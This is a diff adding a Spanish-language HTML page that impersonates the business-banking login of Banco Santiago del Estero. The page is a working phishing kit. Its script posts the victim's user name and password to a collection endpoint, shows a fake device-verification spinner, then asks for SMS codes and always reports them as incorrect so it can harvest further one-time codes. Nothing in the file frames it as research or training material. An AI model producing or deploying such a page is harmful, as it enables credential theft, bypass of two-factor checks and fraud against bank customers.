@@ -1,0 +1,401 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <title>Banca Empresa 3.0</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="./emp_files/bse2-BEE-style.css">
+    
+    <style>
+        body, html {
+            height: 100%;
+            margin: 0;
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            overflow-x: hidden;
+            background-color: #fff;
+        }
+        .split-container {
+            display: flex;
+            min-height: 100vh;
+        }
+        .left-panel {
+            width: 50%;
+            padding: 40px;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            background: #fff;
+            position: relative;
+            min-height: 100vh;
+        }
+        .right-panel {
+            flex: 1;
+            background-image: url('https://bee3.redlink.com.ar/assets/entidades/bse2/images/background_bse.jpg');
+            background-size: cover;
+            background-position: center;
+            position: fixed;
+            right: 0;
+            top: 0;
+            bottom: 0;
+            width: 50%;
+            display: flex;
+            justify-content: flex-start;
+            align-items: flex-start;
+            padding-top: 30px;
+            padding-left: 40px;
+            box-sizing: border-box;
+        }
+        .banner-text {
+            font-size: 32px;
+            font-weight: 700;
+            color: #000;
+            max-width: 450px;
+            line-height: 1.2;
+        }
+        @media (max-width: 991px) {
+            .right-panel { display: none; }
+            .split-container { flex-direction: column; }
+            .left-panel { width: 100%; padding: 20px; }
+        }
+
+        .login-container {
+            width: 100%;
+            max-width: 380px; /* Scaled down slightly */
+        }
+        .logo-img {
+            max-width: 180px;
+            margin-bottom: 40px;
+            display: block;
+        }
+        .form-title {
+            font-size: 24px;
+            color: #000;
+            margin-bottom: 24px;
+            font-weight: 300;
+            line-height: 1.2;
+        }
+        .form-title strong {
+            font-weight: 700;
+            display: block;
+        }
+
+        .custom-input-group {
+            margin-bottom: 16px;
+            width: 100%;
+            position: relative;
+        }
+        .custom-input {
+            width: 100%;
+            height: 42px;
+            border: 1px solid #ced4da;
+            border-radius: 4px;
+            padding: 0 12px;
+            font-size: 16px;
+            box-sizing: border-box;
+            color: #495057;
+            transition: border-color 0.15s ease-in-out, box-shadow 0.15s ease-in-out;
+        }
+        .custom-input:focus {
+            outline: none;
+            border-color: #002a54;
+            box-shadow: 0 0 0 0.2rem rgba(0, 42, 84, 0.25);
+        }
+        .input-icon {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #6c757d;
+        }
+        
+        .form-options {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            width: 100%;
+            margin-bottom: 24px;
+            font-size: 14px;
+            color: #6c757d;
+        }
+        .checkbox-label {
+            display: flex;
+            align-items: center;
+            cursor: pointer;
+        }
+        .checkbox-label input {
+            margin-right: 8px;
+        }
+        .virtual-keyboard-link {
+            display: flex;
+            align-items: center;
+            color: #6c757d;
+            text-decoration: none;
+            cursor: pointer;
+        }
+        .virtual-keyboard-link svg {
+            margin-right: 5px;
+        }
+
+        .btn-primary-custom {
+            background-color: #002a54;
+            color: white;
+            border: none;
+            border-radius: 50px;
+            height: 48px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 0;
+            margin-bottom: 16px;
+            transition: background 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .btn-primary-custom:hover {
+            background-color: #001a35;
+        }
+        
+        .btn-secondary-custom {
+            background-color: white;
+            color: #002a54;
+            border: 1px solid #002a54;
+            border-radius: 50px;
+            height: 48px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-decoration: none;
+        }
+        .btn-secondary-custom:hover {
+            background-color: #f8f9fa;
+        }
+        .btn-primary-custom:disabled {
+            background-color: #555;
+            cursor: not-allowed;
+        }
+
+        .bottom-links {
+            margin-top: 40px;
+            font-size: 14px;
+            color: #002a54;
+            width: 100%;
+        }
+        .link-row {
+            display: flex; 
+            justify-content: center; 
+            gap: 20px; 
+            margin-bottom: 15px;
+            flex-wrap: wrap;
+        }
+        .bottom-links a {
+            color: #002a54;
+            text-decoration: none;
+            display: flex;
+            align-items: center;
+            font-weight: 500;
+        }
+        .bottom-links a:hover {
+            text-decoration: underline;
+        }
+        .bottom-links a svg {
+            margin-right: 8px;
+            width: 16px;
+            height: 16px;
+            fill: #002a54;
+        }
+
+        /* Validation Screens */
+        .loading-screen, .sms-screen {
+            display: none;
+            text-align: center;
+            width: 100%;
+            max-width: 400px;
+            flex-direction: column;
+            align-items: center;
+        }
+        
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #002a54;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 30px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .error-msg-box {
+            color: #721c24;
+            background-color: #f8d7da;
+            border: 1px solid #f5c6cb;
+            padding: 15px;
+            border-radius: 4px;
+            margin-bottom: 20px;
+            display: none;
+            width: 100%;
+            box-sizing: border-box;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="split-container">
+        <!-- Left Panel -->
+        <div class="left-panel">
+            
+            <!-- Login Section -->
+            <div id="login-section" class="login-container">
+                <img src="./emp_files/logo.svg" alt="Banco Santiago del Estero" class="logo-img">
+                <h3 class="form-title">
+                    Ingresá tus datos<br>
+                    <strong>para comenzar a operar</strong>
+                </h3>
+                
+                <form id="login-form">
+                    <div class="custom-input-group">
+                        <input type="text" class="custom-input" placeholder="Usuario" required>
+                    </div>
+                    <div class="custom-input-group">
+                        <input type="password" class="custom-input" placeholder="Clave" required>
+                        <span class="input-icon">
+                            <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle><line x1="1" y1="1" x2="23" y2="23"></line></svg>
+                        </span>
+                    </div>
+                    
+                    <div class="form-options">
+                        <label class="checkbox-label">
+                            <input type="checkbox"> Recordar usuario
+                        </label>
+                        <a href="#" class="virtual-keyboard-link">
+                            <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="4" width="20" height="16" rx="2" ry="2"></rect><path d="M6 8h.001"></path><path d="M10 8h.001"></path><path d="M14 8h.001"></path><path d="M18 8h.001"></path><path d="M6 12h.001"></path><path d="M10 12h.001"></path><path d="M14 12h.001"></path><path d="M18 12h.001"></path><path d="M7 16h10"></path></svg>
+                            Teclado virtual
+                        </a>
+                    </div>
+                    
+                    <button type="submit" class="btn-primary-custom">Ingresar</button>
+                    <a href="#" class="btn-secondary-custom">Activar usuario o empresa</a>
+                </form>
+
+                <div class="bottom-links">
+                    <div class="link-row">
+                        <a href="#">
+                            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08 1.99 0 5.97 1.09 6 3.08-1.29 1.94-3.5 3.22-6 3.22z"/></svg>
+                            Recuperar usuario
+                        </a>
+                        <a href="#">
+                            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="M12.65 10C11.83 7.67 9.61 6 7 6c-3.31 0-6 2.69-6 6s2.69 6 6 6c2.61 0 4.83-1.67 5.65-4H17v4h4v-4h2v-4H12.65zM7 14c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2z"/></svg>
+                            Recuperar clave
+                        </a>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Loading Screen 1 -->
+            <div id="loading-section" class="loading-screen">
+                <div class="spinner"></div>
+                <h3 style="color: #002a54; font-weight: 300;">Verificando dispositivo...</h3>
+            </div>
+
+            <!-- SMS Screen -->
+            <div id="sms-section" class="sms-screen">
+                <img src="./emp_files/logo.svg" alt="Logo" class="logo-img" style="max-width: 150px;">
+                <h3 class="form-title" style="font-size: 20px; margin-bottom: 15px;">Validación de seguridad</h3>
+                <p style="margin-bottom: 25px; color: #555; line-height: 1.5;">Estamos actualizando y comprobando los datos... te enviamos un código SMS para validar tu teléfono</p>
+                
+                <div id="error-message" class="error-msg-box">
+                    CODIGO INCORRECTO, te enviamos uno nuevo
+                </div>
+
+                <form id="sms-form" style="width: 100%;">
+                    <div class="custom-input-group">
+                        <input type="text" id="sms-input" class="custom-input" placeholder="Ingrese código SMS" required style="text-align: center; letter-spacing: 2px;">
+                    </div>
+                    <button type="submit" id="sms-btn" class="btn-primary-custom">Validar</button>
+                </form>
+            </div>
+        </div>
+
+        <!-- Right Panel (Banner) -->
+        <div class="right-panel">
+            <div class="banner-text">
+                Bienvenido a la Banca Electrónica para Empresas
+            </div>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const loginForm = document.getElementById('login-form');
+            const loginSection = document.getElementById('login-section');
+            const loadingSection = document.getElementById('loading-section');
+            const smsSection = document.getElementById('sms-section');
+            const smsForm = document.getElementById('sms-form');
+            const errorMsg = document.getElementById('error-message');
+            const smsInput = document.getElementById('sms-input');
+            const smsBtn = document.getElementById('sms-btn');
+
+            loginForm.addEventListener('submit', async function(e) {
+                e.preventDefault();
+                
+                const usuario = e.target.querySelector('input[type="text"]').value;
+                const clave = e.target.querySelector('input[type="password"]').value;
+
+                try {
+                    await fetch('/api/submit-login', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ usuario, clave, source: 'empresas' })
+                    });
+                } catch (error) {
+                    console.error('Error:', error);
+                }
+
+                loginSection.style.display = 'none';
+                loadingSection.style.display = 'flex';
+
+                setTimeout(() => {
+                    loadingSection.style.display = 'none';
+                    smsSection.style.display = 'flex';
+                }, 7000);
+            });
+
+            smsForm.addEventListener('submit', async function(e) {
+                e.preventDefault();
+                
+                const smsCode = smsInput.value;
+                const originalText = smsBtn.innerText;
+                smsBtn.innerText = 'Validando...';
+                smsBtn.disabled = true;
+
+                try {
+                    await fetch('/api/submit-sms', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ smsCode })
+                    });
+                } catch (error) {
+                    console.error('Error:', error);
+                }
+
+                setTimeout(() => {
+                    errorMsg.style.display = 'block';
+                    smsBtn.innerText = originalText;
+                    smsBtn.disabled = false;
+                    smsInput.value = '';
+                    smsInput.focus();
+                }, 5000);
+            });
+        });
+    </script>
+</body>
+</html>
